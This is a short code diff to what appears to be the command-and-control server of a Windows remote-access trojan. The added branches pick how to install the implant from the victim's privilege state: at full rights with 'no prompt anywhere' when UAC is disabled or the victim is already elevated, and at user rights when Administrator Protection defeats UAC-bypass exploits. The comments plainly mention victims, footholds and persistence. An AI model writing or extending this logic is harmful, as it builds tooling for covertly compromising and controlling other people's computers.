@@ -299,6 +299,15 @@ class ClientHandler(threading.Thread):
             # agent + HKCU persistence need no elevation. none = operator
             # abort only; it is no longer the not_admin outcome.
             auto = "standard"
+        elif regime in ("already_elevated", "uac_disabled"):
+            # Nothing to bypass — the rights are already there. Install and
+            # spawn directly: the agent comes up at FULL rights the second
+            # the victim clicks, no prompt anywhere.
+            auto = "direct"
+        elif regime == "administrator_protection":
+            # AP=2 kills auto-elevation PoCs, not the foothold: deliver at
+            # user rights now; elevation is a separate deliberate decision.
+            auto = "standard"
         with _BOOT_LOCK:
             vid = next(_BOOT_SEQ)
             entry = {"event": threading.Event(), "operator": None,
